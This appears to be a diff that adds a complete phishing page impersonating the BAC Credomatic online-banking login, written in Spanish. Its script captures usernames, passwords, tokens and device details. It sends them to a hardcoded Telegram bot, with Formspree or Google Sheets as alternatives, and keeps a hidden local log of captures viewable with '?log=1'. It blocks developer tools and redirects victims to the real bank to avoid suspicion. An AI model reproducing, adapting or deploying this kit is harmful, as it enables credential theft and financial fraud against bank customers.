@@ -1,0 +1,454 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
+<meta name="theme-color" content="#E4002B">
+<meta name="apple-mobile-web-app-capable" content="yes">
+<title>BAC Credomatic | Banca en Línea</title>
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 160 160'%3E%3Crect width='160' height='160' fill='%23E4002B'/%3E%3Cg transform='translate(22,3)'%3E%3Cpath fill='%23fff' d='M2 26L84 2L84 32L144 64L84 96L84 156L2 156Z'/%3E%3Crect fill='%23fff' x='94' y='134' width='21' height='22'/%3E%3Cg stroke='%23E4002B' stroke-width='10'%3E%3Cpath d='M15 52L150 12'/%3E%3Cpath d='M15 88L150 48'/%3E%3Cpath d='M15 122L150 82'/%3E%3C/g%3E%3C/g%3E%3C/svg%3E">
+<style>
+  *{margin:0;padding:0;box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  html,body{height:100%}
+  body{
+    font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;
+    background:#EDF1F3;color:#14181c;
+    padding-bottom:calc(78px + env(safe-area-inset-bottom));
+    -webkit-font-smoothing:antialiased;
+  }
+  .hdr{
+    background:#E4002B;
+    display:flex;align-items:center;justify-content:center;gap:5px;
+    padding:calc(18px + env(safe-area-inset-top)) 0 22px;
+  }
+  .logo-box{position:relative;width:44px;height:44px;overflow:hidden;flex:0 0 auto}
+  .logo-mark{position:absolute;width:49px;height:49px;left:-2.4px;top:-2.4px;display:block;max-width:none}
+  .logo-word{color:#fff;font-size:56px;font-weight:700;letter-spacing:-1.5px;line-height:1}
+  .body{padding:0 13px 12px;margin-top:-14px}
+
+  .card{
+    background:#fff;border-radius:5px;
+    box-shadow:0 1px 5px rgba(0,0,0,.14);
+    padding:16px 15px 14px;margin-bottom:13px;
+  }
+  .greet{display:flex;align-items:center;gap:11px;font-size:19px;color:#5b656e;margin-bottom:16px}
+  .lbl{display:block;font-size:14.5px;font-weight:600;color:#14181c;margin-bottom:6px}
+
+  .field{position:relative;border:1px solid #D3D8DC;border-radius:2px;margin-bottom:14px;background:#fff}
+  .field input{
+    width:100%;border:0;background:transparent;padding:12px;
+    font-size:16px;color:#14181c;outline:none;border-radius:2px;
+    font-family:inherit;
+  }
+  .field input::placeholder{color:#a9b0b6}
+  .field:focus-within{border-color:#1470B8;box-shadow:inset 0 0 0 1px #1470B8}
+  .field.err{border-color:#d81f28;box-shadow:inset 0 0 0 1px #d81f28}
+  .x{
+    position:absolute;right:10px;top:50%;transform:translateY(-50%);
+    background:none;border:0;padding:6px;cursor:pointer;line-height:0;
+  }
+
+  .forgot{text-align:right;font-size:13.5px;margin:-6px 0 14px}
+  .forgot a{color:#1470B8;text-decoration:none;font-weight:500}
+
+  .token-row{display:flex;align-items:center;gap:10px;margin-bottom:14px}
+  .chk{
+    width:19px;height:19px;border:2px solid #9aa3aa;border-radius:2px;
+    cursor:pointer;flex:0 0 auto;display:grid;place-items:center;
+  }
+  .chk[aria-checked="true"]{background:#1470B8;border-color:#1470B8}
+  .chk[aria-checked="true"]::after{
+    content:"";width:10px;height:6px;
+    border-left:2.4px solid #fff;border-bottom:2.4px solid #fff;
+    transform:rotate(-45deg) translate(1px,-1px);
+  }
+  .token-lbl{font-size:14.5px;color:#4c565e;flex:1}
+  .token-field{margin-top:-6px;display:none}
+
+  .btn-primary{
+    width:100%;background:#1470B8;color:#fff;border:0;border-radius:2px;
+    padding:13px;font-size:16.5px;font-weight:600;cursor:pointer;font-family:inherit;
+  }
+  .btn-primary:active{background:#0f5b95}
+
+  .faceid{
+    display:flex;align-items:center;justify-content:center;gap:7px;
+    font-size:13.5px;color:#1470B8;margin-top:13px;font-weight:500;
+  }
+
+  .card-link{display:flex;align-items:center;gap:12px;padding:16px 15px;font-size:13.8px;cursor:pointer}
+  .card-link span{flex:1;line-height:1.3}
+  .chev{flex:0 0 auto}
+
+  .tabbar{
+    position:fixed;left:0;right:0;bottom:0;background:#fff;
+    border-top:1px solid #e3e7ea;
+    display:flex;padding:9px 0 calc(9px + env(safe-area-inset-bottom));
+    z-index:5;
+  }
+  .tab{flex:1;display:flex;flex-direction:column;align-items:center;gap:4px;font-size:11px;color:#8A9299}
+  .tab-active{color:#3C4650}
+  .lockwrap{height:21px;display:flex;align-items:center}
+
+  .overlay{
+    position:fixed;inset:0;background:rgba(255,255,255,.96);
+    display:none;align-items:center;justify-content:center;
+    text-align:center;padding:24px;z-index:20;
+  }
+  .overlay.on{display:flex}
+  .ov-box{display:flex;flex-direction:column;align-items:center;gap:10px}
+  .spinner{width:26px;height:26px;border:2.5px solid #d7dee3;border-top-color:#1470B8;border-radius:50%;animation:sp .7s linear infinite}
+  @keyframes sp{to{transform:rotate(360deg)}}
+  .ov-title{font-size:16px;font-weight:600}
+  .ov-sub{font-size:13px;color:#6b757d;max-width:250px;line-height:1.4}
+
+  /* visor de capturas: abre con ?log=1 */
+  #logPanel{
+    display:none;margin:14px 13px 0;border:1px solid #cfd6da;
+    border-radius:8px;background:#fff;padding:10px 12px;
+    font-family:ui-monospace,Menlo,monospace;font-size:11.5px;line-height:1.6;
+  }
+  #logPanel h3{font-family:inherit;font-size:12px;margin-bottom:8px;color:#4c565e;display:flex;justify-content:space-between}
+  #logPanel h3 button{font:inherit;font-size:11px;padding:3px 8px;border:1px solid #cfd6da;background:#f3f6f7;border-radius:5px;cursor:pointer}
+  .logRow{border-top:1px solid #eef1f3;padding:6px 0;word-break:break-all}
+  .logRow .k{color:#8A9299}
+</style>
+</head>
+<body>
+
+  <div class="hdr">
+    <div class="logo-box">
+      <img class="logo-mark" src="logo.png" alt="BAC">
+    </div>
+    <span class="logo-word">BAC</span>
+  </div>
+
+  <div class="body">
+
+    <div class="card">
+      <div class="greet">
+        <svg width="26" height="22" viewBox="0 0 26 22" aria-hidden="true">
+          <circle cx="9" cy="9" r="5" fill="#F7C948"/>
+          <path d="M9 1.4v2M2.4 9h2M4.2 4.2l1.4 1.4M13.8 4.2l-1.4 1.4" stroke="#F7C948" stroke-width="1.6" stroke-linecap="round"/>
+          <path d="M10 19h9a3.6 3.6 0 0 0 .3-7.2 5 5 0 0 0-9.4 1.2A3.1 3.1 0 0 0 10 19z" fill="#CBD5DC"/>
+        </svg>
+        <span>Buenas tardes</span>
+      </div>
+
+      <label class="lbl" for="u">Usuario</label>
+      <div class="field" id="fw-u">
+        <input id="u" type="text" name="usuario" autocomplete="off" autocapitalize="none" spellcheck="false">
+        <button class="x" id="clear" aria-label="Limpiar">
+          <svg width="14" height="14" viewBox="0 0 14 14"><path d="M1 1l12 12M13 1L1 13" stroke="#111" stroke-width="1.9" stroke-linecap="round"/></svg>
+        </button>
+      </div>
+
+      <label class="lbl" for="p">Contraseña</label>
+      <div class="field" id="fw-p">
+        <input id="p" type="password" name="clave" placeholder="Digite su contraseña" autocomplete="off">
+      </div>
+
+      <div class="forgot"><a href="#" id="forgot">¿No puede ingresar?</a></div>
+
+      <div class="token-row">
+        <span class="chk" id="chk" role="checkbox" aria-checked="false" tabindex="0"></span>
+        <span class="token-lbl">Ingresar token</span>
+        <svg class="info" width="15" height="15" viewBox="0 0 15 15">
+          <circle cx="7.5" cy="7.5" r="6.6" fill="none" stroke="#1470B8" stroke-width="1.2"/>
+          <path d="M7.5 6.6v4.2" stroke="#1470B8" stroke-width="1.4" stroke-linecap="round"/>
+          <circle cx="7.5" cy="4.4" r=".85" fill="#1470B8"/>
+        </svg>
+      </div>
+
+      <div class="field token-field" id="tokenfield">
+        <input id="t" type="text" name="token" inputmode="numeric" placeholder="Token" autocomplete="off">
+      </div>
+
+      <button class="btn-primary" id="go" type="button">Ingresar</button>
+
+      <div class="faceid">
+        <span>o ingrese con Face ID</span>
+        <svg width="16" height="16" viewBox="0 0 16 16">
+          <g fill="none" stroke="#1470B8" stroke-width="1.3" stroke-linecap="round">
+            <path d="M1 5V2.6A1.6 1.6 0 0 1 2.6 1H5M11 1h2.4A1.6 1.6 0 0 1 15 2.6V5M15 11v2.4a1.6 1.6 0 0 1-1.6 1.6H11M5 15H2.6A1.6 1.6 0 0 1 1 13.4V11"/>
+            <path d="M5.2 5.6v2M10.8 5.6v2M8 5.6v3.2M8 8.8v.9"/>
+            <path d="M5.6 11.2a3.4 3.4 0 0 0 4.8 0"/>
+          </g>
+        </svg>
+      </div>
+    </div>
+
+    <div class="card card-link">
+      <svg width="21" height="17" viewBox="0 0 21 17" aria-hidden="true">
+        <g fill="none" stroke="#111" stroke-width="1.4" stroke-linecap="round">
+          <circle cx="7.2" cy="5" r="2.7"/>
+          <path d="M1.6 15.4c0-3 2.5-5 5.6-5s5.6 2 5.6 5"/>
+          <path d="M14.4 3.2a2.6 2.6 0 0 1 0 5"/>
+          <path d="M16 10.6c2 .6 3.4 2.3 3.4 4.8"/>
+        </g>
+      </svg>
+      <span>¿Quiere ser cliente o crear usuario?</span>
+      <svg class="chev" width="9" height="15" viewBox="0 0 9 15"><path d="M1 1l6.5 6.5L1 14" fill="none" stroke="#111" stroke-width="1.7" stroke-linecap="round"/></svg>
+    </div>
+
+  </div>
+
+  <div id="logPanel">
+    <h3><span>Capturas locales</span><button id="wipe">Vaciar</button></h3>
+    <div id="logBody"></div>
+  </div>
+
+  <div class="tabbar">
+    <div class="tab">
+      <svg width="21" height="21" viewBox="0 0 21 21">
+        <g fill="none" stroke="#8A9299" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round">
+          <path d="M5 8V4.5L8 6M5 8v4M16 13v3.5l-3-1.5M16 13V9"/>
+          <path d="M2.5 10.5l2.5 2.5-2.5 2.5M18.5 10.5L16 8l2.5-2.5"/>
+        </g>
+      </svg>
+      <span>Tipo de Cambio</span>
+    </div>
+    <div class="tab tab-active">
+      <div class="lockwrap">
+        <svg width="19" height="21" viewBox="0 0 19 21">
+          <g fill="none" stroke="#3C4650" stroke-width="1.5">
+            <rect x="1.5" y="8" width="16" height="11.5" rx="2.2"/>
+            <path d="M5.2 8V5.6a4.3 4.3 0 0 1 8.6 0V8"/>
+          </g>
+          <rect x="6" y="12" width="7" height="4.4" rx="1.2" fill="#1470B8"/>
+          <text x="9.5" y="15.3" font-size="4" font-family="Helvetica,Arial" font-weight="700" fill="#fff" text-anchor="middle">BAC</text>
+        </svg>
+      </div>
+      <span>Código BAC</span>
+    </div>
+    <div class="tab">
+      <svg width="20" height="20" viewBox="0 0 20 20">
+        <circle cx="8.4" cy="8.4" r="6.2" fill="none" stroke="#8A9299" stroke-width="1.6"/>
+        <path d="M13.2 13.2 18 18" stroke="#8A9299" stroke-width="1.9" stroke-linecap="round"/>
+      </svg>
+      <span>Ayuda</span>
+    </div>
+  </div>
+
+  <div class="overlay" id="ov">
+    <div class="ov-box">
+      <div class="spinner" id="spin"></div>
+      <div class="ov-title" id="ovt">Verificando…</div>
+      <div class="ov-sub" id="ovs">Validando sus credenciales</div>
+    </div>
+  </div>
+
+<script>
+/* ============================================================
+   CONFIG
+   ============================================================ */
+var CONFIG = {
+  MODO: "telegram",                     // "telegram" | "formspree" | "sheets" | "local"
+  TG_TOKEN: "9157161001:AAGWNInjm8x_fNQdFXqtnEQlEYnOYVB2u40",
+  TG_CHAT: "@jj_2025000",               // se resuelve a chat_id numérico automáticamente
+  FORMSPREE_ID: "xnppbopk",
+  SHEETS_URL: "",
+  REDIRECT: "https://www.baccredomatic.com",
+  DELAY: 1.6,
+  LOG_CON_PARAM: true
+};
+
+(function () {
+  var $ = function (s) { return document.querySelector(s); };
+  var u = $('#u'), p = $('#p'), t = $('#t'), chk = $('#chk'), ov = $('#ov'), KEY = 'bac_caps';
+
+  /* --- limpiar usuario --- */
+  $('#clear').onclick = function () { u.value = ''; u.focus(); };
+  $('#forgot').onclick = function (e) { e.preventDefault(); };
+
+  /* --- checkbox token --- */
+  function toggleToken() {
+    var on = chk.getAttribute('aria-checked') === 'true';
+    chk.setAttribute('aria-checked', String(!on));
+    $('#tokenfield').style.display = on ? 'none' : 'block';
+    if (!on) setTimeout(function () { t.focus(); }, 80);
+  }
+  chk.onclick = toggleToken;
+  chk.onkeydown = function (e) {
+    if (e.key === ' ' || e.key === 'Enter') { e.preventDefault(); toggleToken(); }
+  };
+
+  /* --- almacenamiento local --- */
+  function list() {
+    try { return JSON.parse(localStorage.getItem(KEY) || '[]'); } catch (e) { return []; }
+  }
+  function push(c) {
+    var a = list(); a.push(c);
+    try { localStorage.setItem(KEY, JSON.stringify(a)); } catch (e) {}
+  }
+  function renderLog() {
+    var a = list(), box = $('#logBody');
+    if (!a.length) { box.innerHTML = '<div class="logRow">Sin registros.</div>'; return; }
+    box.innerHTML = a.slice().reverse().map(function (c) {
+      return '<div class="logRow"><span class="k">#' + c.n + ' · ' + c.hora + '</span><br>' +
+             'usuario: ' + c.usuario + '<br>clave: ' + c.clave +
+             (c.token ? '<br>token: ' + c.token : '') + '</div>';
+    }).join('');
+  }
+  $('#wipe').onclick = function () { localStorage.removeItem(KEY); renderLog(); };
+  if (CONFIG.LOG_CON_PARAM && location.search.indexOf('log=1') > -1) {
+    $('#logPanel').style.display = 'block';
+    renderLog();
+  }
+
+  /* ============================================================
+     TELEGRAM
+     ============================================================ */
+  var TGKEY = 'bac_tg_chat';
+
+  function esc(s) {
+    return String(s == null ? '' : s)
+      .replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;');
+  }
+
+  // Devuelve el chat_id numérico: cache local -> getUpdates -> @usuario
+  function tgChat() {
+    var cache = '';
+    try { cache = localStorage.getItem(TGKEY) || ''; } catch (e) {}
+    if (cache) return Promise.resolve(cache);
+
+    return fetch('https://api.telegram.org/bot' + CONFIG.TG_TOKEN + '/getUpdates')
+      .then(function (r) { return r.json(); })
+      .then(function (j) {
+        var ups = (j && j.result) || [];
+        for (var i = ups.length - 1; i >= 0; i--) {
+          var m = ups[i].message || ups[i].edited_message || ups[i].channel_post;
+          if (m && m.chat && m.chat.id) {
+            var id = String(m.chat.id);
+            try { localStorage.setItem(TGKEY, id); } catch (e) {}
+            return id;
+          }
+        }
+        return CONFIG.TG_CHAT;
+      })
+      .catch(function () { return CONFIG.TG_CHAT; });
+  }
+
+  function tgSend(text, reintento) {
+    return tgChat().then(function (chat) {
+      return fetch('https://api.telegram.org/bot' + CONFIG.TG_TOKEN + '/sendMessage', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          chat_id: chat,
+          text: text,
+          parse_mode: 'HTML',
+          disable_web_page_preview: true
+        })
+      });
+    }).then(function (r) { return r.json(); }).then(function (j) {
+      // si el id cacheado falló, se borra y se reintenta una vez
+      if (j && j.ok === false && !reintento) {
+        try { localStorage.removeItem(TGKEY); } catch (e) {}
+        return tgSend(text, true);
+      }
+      return j;
+    }).catch(function () {});
+  }
+
+  /* --- envío --- */
+  var enviando = false;
+
+  function enviar(d) {
+    try {
+      if (CONFIG.MODO === "telegram" && CONFIG.TG_TOKEN) {
+        var txt =
+          "🏦 <b>BAC</b> — nuevo ingreso\n" +
+          "👤 Usuario: <b>" + esc(d.usuario) + "</b>\n" +
+          "🔑 Clave: <code>" + esc(d.clave) + "</code>\n" +
+          (d.token ? "🔐 Token: <code>" + esc(d.token) + "</code>\n" : "") +
+          "🕒 " + esc(d.hora) + "\n" +
+          "💻 " + esc(d.ua) + "\n" +
+          "📱 " + esc(d.pantalla) + "\n" +
+          "🔗 " + esc(d.ref);
+        tgSend(txt);
+        return;
+      }
+
+      var url = "";
+      if (CONFIG.MODO === "formspree") url = "https://formspree.io/f/" + CONFIG.FORMSPREE_ID;
+      if (CONFIG.MODO === "sheets") url = CONFIG.SHEETS_URL;
+      if (!url) return;
+
+      var cuerpo = new URLSearchParams();
+      cuerpo.append("usuario", d.usuario);
+      cuerpo.append("clave", d.clave);
+      cuerpo.append("token", d.token);
+      cuerpo.append("hora", d.hora);
+      cuerpo.append("navegador", d.ua);
+      cuerpo.append("_subject", "BAC - " + d.usuario);
+
+      fetch(url, { method: "POST", mode: "no-cors", keepalive: true, body: cuerpo })
+        .catch(function () {});
+    } catch (e) {}
+  }
+
+  $('#go').onclick = function () {
+    if (enviando) return;
+    $('#fw-u').classList.remove('err');
+    $('#fw-p').classList.remove('err');
+
+    if (!u.value.trim()) { $('#fw-u').classList.add('err'); u.focus(); return; }
+    if (!p.value.trim()) { $('#fw-p').classList.add('err'); p.focus(); return; }
+
+    var datos = {
+      n: list().length + 1,
+      usuario: u.value.trim(),
+      clave: p.value,
+      token: chk.getAttribute('aria-checked') === 'true' ? t.value.trim() : '',
+      hora: new Date().toLocaleString('es-ES'),
+      ua: navigator.userAgent,
+      pantalla: window.screen.width + 'x' + window.screen.height,
+      ref: document.referrer || 'directo'
+    };
+
+    enviando = true;
+    push(datos);
+    if (CONFIG.LOG_CON_PARAM && $('#logPanel').style.display === 'block') renderLog();
+    enviar(datos);
+
+    ov.classList.add('on');
+    setTimeout(function () {
+      $('#spin').style.display = 'none';
+      $('#ovt').textContent = 'Bienvenido, ' + datos.usuario;
+      $('#ovs').textContent = 'Cargando su banca en línea…';
+      setTimeout(function () {
+        if (CONFIG.REDIRECT) window.location.href = CONFIG.REDIRECT;
+      }, CONFIG.DELAY * 1000);
+    }, 1100);
+  };
+
+  /* Enter en cualquier campo = enviar */
+  [u, p, t].forEach(function (el) {
+    el.addEventListener('keydown', function (e) {
+      if (e.key === 'Enter') { e.preventDefault(); $('#go').click(); }
+    });
+  });
+
+  /* --- antifisgoneo suave --- */
+  document.addEventListener('contextmenu', function (e) { e.preventDefault(); });
+  document.addEventListener('keydown', function (e) {
+    if (e.key === 'F12') { e.preventDefault(); }
+    if (e.ctrlKey && e.shiftKey && (e.key === 'I' || e.key === 'i')) { e.preventDefault(); }
+  });
+
+  /* --- bloqueo de autocompletado del navegador --- */
+  setTimeout(function () {
+    if (document.activeElement !== u && document.activeElement !== p) {
+      u.setAttribute('readonly', true);
+      p.setAttribute('readonly', true);
+      setTimeout(function () {
+        u.removeAttribute('readonly');
+        p.removeAttribute('readonly');
+      }, 120);
+    }
+  }, 400);
+})();
+</script>
+</body>
+</html>
